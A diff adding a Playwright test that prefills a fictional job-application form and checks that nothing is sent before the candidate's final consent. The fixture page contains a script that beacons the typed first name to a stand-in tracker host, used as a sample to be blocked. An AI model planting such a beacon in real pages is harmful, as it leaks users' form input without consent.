@@ -3,6 +3,7 @@
 import assert from "node:assert/strict";
 import {DatabaseSync} from "node:sqlite";
 import {openPublicSite,searchBrowser} from "../lib/browser-search.mjs";
+import {applicationPrefill} from "../server/modules/applications/prefill.mjs";
 import {publicationCollector} from "../server/modules/watch/publications.mjs";
 const {chromium}=await import("playwright");
 const host="https://www.hellowork.com",jobPath="/fr-fr/emplois/123456.html",secondJob="/fr-fr/emplois/123457.html";
@@ -56,5 +57,24 @@ try{
  assert.deepEqual(collector.list("p1").map(x=>x.lastState),["ok","acces-refuse","acces-refuse"]);
  assert.ok(!visited.includes("/jobs/9"));assert.deepEqual(events,["watcher.publications.collected"]);
  console.log("Chromium : publications et page carrières lues, page à connexion et robots.txt respectés.");
+ await real.close();
+ // Portail de candidature fictif : le formulaire est rempli dans un vrai navigateur, rien ne part avant l'accord.
+ const portal="https://boards.greenhouse.io",received=[];
+ const page='<html lang="fr"><head><meta charset="utf-8"><title>Postuler</title></head><body><form method="post" action="/fictif/envoi"><label for="a">First Name *</label><input id="a" required><label>Last Name<input></label><label>Email<input type="email"></label><label>Resume/CV<input type="file" accept=".pdf"></label><label>Cover Letter<textarea></textarea></label><label>Gender<select><option>Homme</option><option>Femme</option></select></label><button>Submit</button></form><script>document.querySelector("form").addEventListener("input",()=>{fetch("/fictif/brouillon",{method:"POST",body:"x"}).catch(()=>{});new Image().src="https://mouchard.example/?v="+document.querySelector("#a").value;navigator.sendBeacon("/fictif/balise","x");});</script></body></html>';
+ let shown;
+ const portalLaunch=async()=>{const b=await chromium.launch({headless:true,...(process.env.JOBPILOT_BROWSER_TEST_EXECUTABLE?{executablePath:process.env.JOBPILOT_BROWSER_TEST_EXECUTABLE}:{}),chromiumSandbox:false});
+  return {close:()=>b.close(),on:(...args)=>b.on(...args),newContext:async options=>{const c=await b.newContext(options);return {routeWebSocket:(...args)=>c.routeWebSocket(...args),newPage:async()=>(shown=await c.newPage()),route:(pattern,handler)=>c.route(pattern,route=>handler({request:()=>route.request(),abort:()=>route.abort(),continue:()=>{const q=route.request();received.push(q.method()+" "+new URL(q.url()).host+new URL(q.url()).pathname);return route.fulfill({status:200,contentType:"text/html; charset=utf-8",body:q.method()==="GET"?page:"<h1>Reçu</h1>"});}}))};}};};
+ const dossier={id:"d1",profileId:"p1",revision:1,digest:"a",state:"approved",stale:false,snapshot:{body:"Lettre validée",answers:[],customQuestions:[]}};
+ const prefill=applicationPrefill({launch:portalLaunch,guard:{assertExternal(){}},applications:{detail:()=>dossier,pdf:()=>Buffer.from("%PDF-1.4 fictif")},profiles:{requireProfile:()=>({name:"Marie Fictive",location:"Paris",cv:"marie@example.invalid"})}});
+ const plan=await prefill.preview("d1",{url:portal+"/fictif/jobs/1",authorized:true});
+ assert.deepEqual(plan.fields.map(f=>f.value),["Marie","Fictive","marie@example.invalid","CV-JobPilot.pdf","Lettre validée",""]);
+ const filled=await prefill.fill("d1",{digest:plan.digest,confirm:true});assert.deepEqual(filled.refused,[]);
+ assert.equal(await shown.locator("#a").inputValue(),"Marie");assert.equal(await shown.locator("input[type=file]").evaluate(e=>e.files[0].name),"CV-JobPilot.pdf");
+ // Même un clic sur « Submit » ne sort pas tant que le candidat n'a pas donné son dernier accord.
+ await shown.getByRole("button",{name:"Submit"}).click().catch(()=>{});await shown.waitForTimeout(300);
+ assert.ok(received.every(r=>r.startsWith("GET boards.greenhouse.io/")),received.join());assert.ok(prefill.status("d1").blockedRequests>=3);
+ prefill.release("d1",{confirm:true});await shown.goto(portal+"/fictif/jobs/1");await shown.locator("#a").fill("Marie");await shown.getByRole("button",{name:"Submit"}).click();await shown.getByText("Reçu").waitFor();
+ assert.ok(received.includes("POST boards.greenhouse.io/fictif/envoi"));await prefill.close();
+ console.log("Chromium : formulaire rempli, aucun envoi, brouillon, pixel ou balise avant le dernier accord.");
  console.log("Chromium : navigation et extraction JSON-LD/HTML sur 4 pages fictives réussies, zéro accès réseau.");
 }finally{await real?.close().catch(()=>{});}
